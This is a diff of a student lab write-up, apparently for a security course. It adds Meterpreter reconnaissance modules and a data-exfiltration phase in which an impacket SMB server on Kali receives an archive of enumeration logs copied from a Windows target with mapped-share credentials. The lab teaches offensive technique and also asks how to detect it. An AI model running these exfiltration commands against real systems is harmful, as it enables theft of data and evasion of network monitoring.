@@ -164,7 +164,11 @@ meterpreter > background
 #### Objective: Perform comprehensive reconnaissance on the Windows 10 host using a mix of Meterpreter modules and custom scripting.
 
 1. Module Execution: Utilize at least five (5) distinct Meterpreter modules to gather system information from the Phase 1 attack.
-
+* sysinfo
+* getuid
+* getprivs
+* ipconfig
+* ps
 
 
 
@@ -235,3 +239,60 @@ dir C:\week6
 <img width="955" height="691" alt="image" src="https://github.com/user-attachments/assets/df6a0860-7031-4c90-b859-01baf668f133" />
 
 <img width="1229" height="808" alt="image" src="https://github.com/user-attachments/assets/cb95ba09-21bc-4177-b07a-66a25ad52c00" />
+
+
+### Phase 3: Non-Standard Data Exfiltration
+#### Objective: Exfil the consolidated log file using a protocol other than HTTP/HTTPS to evade standard network monitoring. Note, other than HTTPS doesn’t mean you can’t use OpenSSL/TLS.
+
+1. Exfiltration: Transfer the archive to the **C2 server** using a **non-standard** exfiltration method. Acceptable methods include `DNS` tunneling, `ICMP` encapsulation, `SMB` file sharing, raw sockets with `netcat/ncat`, etc. Standard web protocols are not allowed for this specific step.
+2. Verification on c2: On the C2 server, decompress the archive and verify the integrity and readability of at least one file.
+
+### Documentation for Phase 3
+**Report Section:**
+
+1. Identify the exfiltration method used.
+* I'm going to do **SMB** SMB file transfer over TCP 445 from the target (Windows) to the C2 (Kali).
+2. Provide a technical justification for this choice, specifically addressing how it evades standard network monitoring compared to HTTP/HTTPS.
+3. Detail how an organization could detect this specific exfiltration method (e.g., beaconing patterns, unusual port usage).
+4. Include the commands used to decompress the archive on the C2 server and verify file integrity (e.g., ls, cat of a sample file).
+#### SMB file transfer
+* Make the folder first:
+```
+mkdir -p /home/kali/loot
+```
+* Set up an SMB server pointed at the `/home/kali/` folder to catch the file:
+```
+impacket-smbserver loot /home/kali/loot -smb2support -user champuser -password champpass
+```
+
+* Output Screenshot:
+
+* On the Windows host via RDP, map the share and copy the archive over:
+```
+net use \\10.0.17.25\loot /user:champuser champpass
+```
+
+```
+copy C:\week6\enum_w6.7z \\10.0.17.25\loot\
+```
+
+* Output Screenshot:
+
+#### **Verification on C2**
+* Back on Kali, decompress and verify:
+* 4 commands:
+```
+cd /home/kali/loot
+```
+```
+7z x enum_w6.7z -pSec335
+```
+```
+ls -l
+```
+```
+head -20 01_user_groups_privs.txt
+```
+
+* Output Screenshot:
+* Screenshot the files listed after extraction and show the output of one file.
